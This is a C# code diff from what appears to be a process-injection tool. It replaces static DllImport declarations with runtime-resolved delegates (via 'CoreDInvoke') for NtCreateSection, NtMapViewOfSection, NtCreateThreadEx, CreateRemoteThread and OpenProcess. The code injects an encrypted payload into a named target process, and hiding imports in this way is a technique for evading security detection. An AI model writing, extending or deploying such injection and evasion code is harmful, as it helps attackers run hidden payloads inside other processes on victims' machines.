@@ -22,29 +22,29 @@ namespace Injection
         private static readonly uint MEM_DECOMMIT = 0x00004000;
         private static readonly uint DELETE = 0x00010000;
 
-        [DllImport("ntdll.dll", SetLastError = true, ExactSpelling = true)]
-        static extern UInt32 NtCreateSection(ref IntPtr SectionHandle, UInt32 DesiredAccess, IntPtr ObjectAttributes, ref UInt32 MaximumSize, UInt32 SectionPageProtection, UInt32 AllocationAttributes, IntPtr FileHandle);
+        [UnmanagedFunctionPointer(CallingConvention.StdCall)]
+        public  delegate IntPtr NtCreateSectionDelegate(ref IntPtr SectionHandle, UInt32 DesiredAccess, IntPtr ObjectAttributes, ref UInt32 MaximumSize, UInt32 SectionPageProtection, UInt32 AllocationAttributes, IntPtr FileHandle);
+
+        [UnmanagedFunctionPointer(CallingConvention.StdCall)]
+        public delegate uint NtMapViewOfSectionDelegate(IntPtr SectionHandle, IntPtr ProcessHandle, ref IntPtr BaseAddress, IntPtr ZeroBits, IntPtr CommitSize, out ulong SectionOffset, out int ViewSize, uint InheritDisposition, uint AllocationType, uint Win32Protect);
         
-        [DllImport("ntdll.dll", SetLastError = true)]
-        static extern uint NtMapViewOfSection(IntPtr SectionHandle, IntPtr ProcessHandle, ref IntPtr BaseAddress, IntPtr ZeroBits, IntPtr CommitSize, out ulong SectionOffset, out int ViewSize, uint InheritDisposition, uint AllocationType, uint Win32Protect);
+        [UnmanagedFunctionPointer(CallingConvention.StdCall)]
+        public delegate uint NtUnmapViewOfSectionDelegate(IntPtr hProc, IntPtr baseAddr);
         
-        [DllImport("ntdll.dll", SetLastError = true)]
-        static extern uint NtUnmapViewOfSection(IntPtr hProc, IntPtr baseAddr);     
+        [UnmanagedFunctionPointer(CallingConvention.StdCall)]
+        public delegate int NtCloseDelegate(IntPtr hObject);
         
-        [DllImport("ntdll.dll", ExactSpelling = true, SetLastError = false)]
-        static extern int NtClose(IntPtr hObject);
+        [UnmanagedFunctionPointer(CallingConvention.StdCall)]
+        public delegate IntPtr CreateRemoteThreadDelegate(IntPtr hProcess, IntPtr lpThreadAttributes, uint dwStackSize, IntPtr lpStartAddress, IntPtr lpParameter, uint dwCreationFlags, IntPtr lpThreadId);
         
-        [DllImport("kernel32.dll")]
-        static extern IntPtr CreateRemoteThread(IntPtr hProcess, IntPtr lpThreadAttributes, uint dwStackSize, IntPtr lpStartAddress, IntPtr lpParameter, uint dwCreationFlags, IntPtr lpThreadId);
+        [UnmanagedFunctionPointer(CallingConvention.StdCall)]
+        public delegate uint NtCreateThreadExDelegate(out IntPtr hThread, uint DesiredAccess, IntPtr ObjectAttributes, IntPtr ProcessHandle, IntPtr lpStartAddress, IntPtr lpParameter, [MarshalAs(UnmanagedType.Bool)] bool CreateSuspended, uint StackZeroBits, uint SizeOfStackCommit, uint SizeOfStackReserve, IntPtr lpBytesBuffer);
         
-        [DllImport("ntdll.dll", SetLastError = true)]
-        public static extern uint NtCreateThreadEx(out IntPtr hThread, uint DesiredAccess, IntPtr ObjectAttributes, IntPtr ProcessHandle, IntPtr lpStartAddress, IntPtr lpParameter, [MarshalAs(UnmanagedType.Bool)] bool CreateSuspended, uint StackZeroBits, uint SizeOfStackCommit, uint SizeOfStackReserve, IntPtr lpBytesBuffer);
+        [UnmanagedFunctionPointer(CallingConvention.StdCall)]
+        public delegate bool IsWow64ProcessDelegate([In] IntPtr hProcess, [Out] out bool lpSystemInfo);
         
-        [DllImport("kernel32.dll", SetLastError = true, CallingConvention = CallingConvention.Winapi)]
-        public static extern bool IsWow64Process([In] IntPtr hProcess, [Out] out bool lpSystemInfo);
-        
-        [DllImport("kernel32.dll", SetLastError = true)]
-        public static extern IntPtr OpenProcess(uint processAccess, bool bInheritHandle, int processId);
+        [UnmanagedFunctionPointer(CallingConvention.StdCall)]
+        public delegate IntPtr OpenProcessDelegate(uint processAccess, bool bInheritHandle, int processId);
         
         private byte[] payload;
         public void Inject<T, U>(EncryptedPayload<T,U> encryptedPayload)
@@ -81,6 +81,23 @@ namespace Injection
                 Console.WriteLine("Error: Buffer is empty.");
                 return;
             }
+            IntPtr hNtCreateSection = CoreDInvoke.GetNativeFunctionPointer("ntdll.dll", "NtCreateSection");
+            NtCreateSectionDelegate NtCreateSection = (NtCreateSectionDelegate)Marshal.GetDelegateForFunctionPointer(hNtCreateSection, typeof(NtCreateSectionDelegate));
+            IntPtr hNtMapViewOfSection = CoreDInvoke.GetNativeFunctionPointer("ntdll.dll", "NtMapViewOfSection");
+            NtMapViewOfSectionDelegate NtMapViewOfSection = (NtMapViewOfSectionDelegate)Marshal.GetDelegateForFunctionPointer(hNtMapViewOfSection, typeof(NtMapViewOfSectionDelegate));
+            IntPtr hNtUnmapViewOfSection = CoreDInvoke.GetNativeFunctionPointer("ntdll.dll", "NtUnmapViewOfSection");
+            NtUnmapViewOfSectionDelegate NtUnmapViewOfSection = (NtUnmapViewOfSectionDelegate)Marshal.GetDelegateForFunctionPointer(hNtUnmapViewOfSection, typeof(NtUnmapViewOfSectionDelegate));
+            IntPtr hOpenProcess = CoreDInvoke.GetNativeFunctionPointer("kernel32.dll", "OpenProcess");
+            OpenProcessDelegate OpenProcess = (OpenProcessDelegate)Marshal.GetDelegateForFunctionPointer(hOpenProcess, typeof(OpenProcessDelegate));
+            IntPtr hNtClose = CoreDInvoke.GetNativeFunctionPointer("ntdll.dll", "NtClose");
+            NtCloseDelegate NtClose = (NtCloseDelegate)Marshal.GetDelegateForFunctionPointer(hNtClose, typeof(NtCloseDelegate));
+            IntPtr hCreateRemoteThread = CoreDInvoke.GetNativeFunctionPointer("kernel32.dll", "CreateRemoteThread");
+            CreateRemoteThreadDelegate CreateRemoteThread = (CreateRemoteThreadDelegate)Marshal.GetDelegateForFunctionPointer(hCreateRemoteThread, typeof(CreateRemoteThreadDelegate));
+            IntPtr hNtCreateThreadEx = CoreDInvoke.GetNativeFunctionPointer("ntdll.dll", "NtCreateThreadEx");
+            NtCreateThreadExDelegate NtCreateThreadEx = (NtCreateThreadExDelegate)Marshal.GetDelegateForFunctionPointer(hNtCreateThreadEx, typeof(NtCreateThreadExDelegate));
+            IntPtr hIsWow64Process = CoreDInvoke.GetNativeFunctionPointer("kernel32.dll", "IsWow64Process");
+            IsWow64ProcessDelegate IsWow64Process = (IsWow64ProcessDelegate)Marshal.GetDelegateForFunctionPointer(hIsWow64Process, typeof(IsWow64ProcessDelegate));
+
             Process[] targetProcess = Process.GetProcessesByName(this.processName);
             if (targetProcess.Length == 0)
             {
